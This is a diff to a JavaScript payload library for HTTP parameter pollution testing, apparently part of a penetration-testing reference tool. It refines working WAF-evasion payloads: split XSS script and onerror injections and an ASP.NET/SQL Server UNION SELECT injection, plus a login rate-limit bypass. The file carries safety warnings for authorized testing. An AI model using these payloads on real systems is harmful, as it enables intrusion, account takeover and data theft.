@@ -1,5 +1,6 @@
 const CHANGES_DATA = 'Changes data or signs in if it works. Use your own test account and test records only.'
 const POISONS_CACHE = 'Can leave a bad page in a shared cache that real visitors then receive. Keep a unique cb= value in every request so only you can hit the stored copy.'
+const LOCKS_ACCOUNTS = 'Wrong passwords can lock accounts. Use only accounts you created for the test.'
 const HEAVY = 'Large or repeated requests can slow the target. Agree on limits first and start small.'
 
 const HTTP_PARAMETER_POLLUTION_CATEGORIES = {
@@ -251,18 +252,18 @@ Host: example.com`,
 
   WAF_BYPASS: [
     {
-      name: 'Parameter Fragmentation Bypass',
-      description: 'Split malicious payload across multiple parameters',
-      payload: `GET /search?q=<&q=script&q=>&q=alert&q=(&q=1&q=) HTTP/1.1
+      name: 'Payload in Pieces',
+      description: 'Split a payload over repeated parameters',
+      payload: `GET /search?q=<script>alert(1)//&q=</script> HTTP/1.1
 Host: example.com`,
-      explanation: 'WAF may check individual parameters but not combinations. Fragments reassembled by backend create valid payload.'
+      explanation: 'For servers that join values with a comma, such as ASP.NET. The // turns the comma into a comment, and neither half is a complete payload to a filter.'
     },
     {
-      name: 'Encoding Parameter Bypass',
-      description: 'Use parameter duplication with different encoding',
-      payload: `GET /filter?search=test&search=%3Cscript%3Ealert(1)&search=%3C%2Fscript%3E HTTP/1.1
+      name: 'Encoded Payload in Pieces',
+      description: 'The same split, URL encoded',
+      payload: `GET /filter?search=%3Cscript%3Ealert(1)//&search=%3C%2Fscript%3E HTTP/1.1
 Host: example.com`,
-      explanation: 'WAF may check raw parameters but backend decodes differently. Mixed encoding bypasses filters.'
+      explanation: 'For servers that join values with a comma. Helps when the filter checks the raw text and the server decodes it.'
     },
     {
       name: 'Parameter Name Obfuscation',
@@ -339,17 +340,17 @@ email=allowed@pentest.example&email=blocked@pentest.example&action=create`,
     },
     {
       name: 'XSS Filter Evasion via Pollution',
-      description: 'Bypass XSS filters using duplicate parameters',
-      payload: `GET /comment?text=normal&text=<img&text=%20src=x&text=%20onerror=alert(1)> HTTP/1.1
+      description: 'Split an image tag over two values',
+      payload: `GET /comment?text=<img%20src=x%20&text=%20onerror=alert(1)> HTTP/1.1
 Host: example.com`,
-      explanation: 'XSS filter may check individual parameters but not concatenated result. Fragments bypass detection.'
+      explanation: 'For servers that join values with a comma. It lands between two attributes, where the browser ignores it.'
     },
     {
       name: 'SQL Injection Filter Evasion',
-      description: 'Bypass SQL injection filters with parameter duplication',
-      payload: `GET /profile?id=1&id=1%20UNION%20SELECT%20version()/*&id=*/--%20- HTTP/1.1
+      description: 'Hide the joining commas in SQL comments',
+      payload: `GET /profile?id=1/*&id=*/UNION/*&id=*/SELECT/*&id=*/@@version--%20- HTTP/1.1
 Host: example.com`,
-      explanation: 'SQL filter may check individual parameters but backend concatenates them into valid SQL injection.'
+      explanation: 'For SQL Server behind ASP.NET, which joins values with a comma. Each comma ends up inside /* */. Match the number of columns first.'
     },
     {
       name: 'CSRF Token Bypass with Pollution',
@@ -363,10 +364,11 @@ csrf_token=VALID_TOKEN&csrf_token=INVALID_TOKEN&action=view`,
     },
     {
       name: 'Rate Limiting Bypass via Pollution',
-      description: 'Distribute requests across duplicate parameters',
-      payload: `GET /api/login?username=user1&username=user2&username=user3&password=test HTTP/1.1
+      warning: LOCKS_ACCOUNTS,
+      description: 'Send several names in one login request',
+      payload: `GET /api/login?username={YOUR_TEST_USER_1}&username={YOUR_TEST_USER_2}&password=wrong HTTP/1.1
 Host: example.com`,
-      explanation: 'Rate limiting may count request once, but backend processes three separate operations. Bypasses rate limits.'
+      explanation: 'If the limit counts one name while the server checks another, guesses can go uncounted.'
     }
   ]
 };
@@ -401,8 +403,8 @@ export function searchPayloads(query) {
   );
 }
 
-// Defaults as described in the OWASP Web Security Testing Guide. Proxies, frameworks and settings
-// change them, so the page tells people to check the real target.
+// PHP, Tomcat, ASP.NET and Perl follow the table in the OWASP Web Security Testing Guide 4.2 (WSTG-INPV-04).
+// The other rows are the frameworks' usual defaults. Proxies and settings change them.
 export const BACKEND_PARSING_BEHAVIORS = [
   { backend: 'PHP / Apache', behavior: 'Uses the last value', example: '?id=1&id=2 → 2' },
   { backend: 'JSP, Servlet / Tomcat', behavior: 'getParameter() uses the first value', example: '?id=1&id=2 → 1' },
